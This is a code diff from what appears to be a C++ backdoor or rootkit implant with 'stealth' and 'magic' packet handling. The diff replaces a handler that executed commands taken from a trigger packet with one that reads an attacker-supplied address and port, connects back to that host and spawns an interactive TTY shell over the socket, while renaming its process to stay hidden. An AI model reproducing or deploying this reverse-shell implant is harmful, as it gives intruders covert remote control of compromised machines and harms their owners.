@@ -2,6 +2,7 @@
 #include "magic.hpp"
 #include "handle.hpp"
 #include "stealth.hpp"
+#include "tty.hpp"
 
 #include "mdk_v0.1.0.hpp"
 
@@ -213,29 +214,38 @@ void bpf_handle() {
                         break;
                     } else {
                         set_process_name(g_argc, g_argv, CFG_FORK_PROCESS_NAME);
-                        // char* cmd = (char*)mp->param_6;
-                        // size_t cmd_size = (size_t)mp->param_4;
-                        char*   cmd         = static_cast<char*>(mp->param_6);
-                        size_t  cmd_size    = static_cast<size_t>(mp->param_4);
+                        
+                        in_addr_t   server      = static_cast<in_addr_t>(mp->param_5);  
+                        in_port_t   port        = static_cast<in_port_t>(mp->param_3);
+                        
+                        sockaddr_in remote;
 
-                        std::string cmd_str(cmd, cmd_size);
-
-                        std::vector<std::string> tokens;
-                        std::istringstream iss(cmd_str);
-                        for (std::string tok; iss >> tok; )
-                            tokens.push_back(std::move(tok));
-
-                        if (tokens.empty()) {
-                            return;
+                        // bzero(&remote, sizeof(remote));
+                        (void) mdk::c_memset(&remote, 0, sizeof(remote));
+                        int sock = socket(AF_INET, SOCK_STREAM, IPPROTO_IP);
+                        if (sock < 0) {
+                            exit(0);
                         }
 
-                        std::vector<char*> args;
-                        args.reserve(tokens.size() + 1);
-                        for (auto& s : tokens)
-                            args.push_back(s.data());
-                        args.push_back(nullptr);
+                        timeval tv;
+                        tv.tv_sec  = 3;
+                        tv.tv_usec = 0;
 
-                        execvp(args[0], args.data());
+                        if (setsockopt(sock, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv)) < 0) {
+                            close(sock);
+                            exit(0);
+                        }
+
+                        remote.sin_family       = AF_INET;
+                        remote.sin_port         = port;
+                        remote.sin_addr.s_addr  = server;
+
+                        if (connect(sock, (sockaddr *)&remote, sizeof(remote)) == -1) {
+                            close(sock);
+                            exit(0);
+                        }
+
+                        (void)spawn_tty(sock);
 
                         exit(0);
                     }
